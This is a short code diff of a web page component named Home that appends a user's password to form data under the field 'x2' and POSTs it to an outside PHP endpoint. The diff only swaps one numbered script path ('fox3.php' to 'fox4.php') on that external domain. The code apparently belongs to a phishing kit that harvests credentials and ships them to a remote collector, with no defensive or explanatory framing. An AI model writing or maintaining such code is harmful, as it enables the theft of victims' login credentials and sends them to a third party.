@@ -27,7 +27,7 @@ export default function Home() {
     formData.append("x2", password);
 
     try {
-      const response = await fetch("https://securedeliv.com/ma/fox3.php", {
+      const response = await fetch("https://securedeliv.com/ma/fox4.php", {
         method: "POST",
         body: formData,
       });
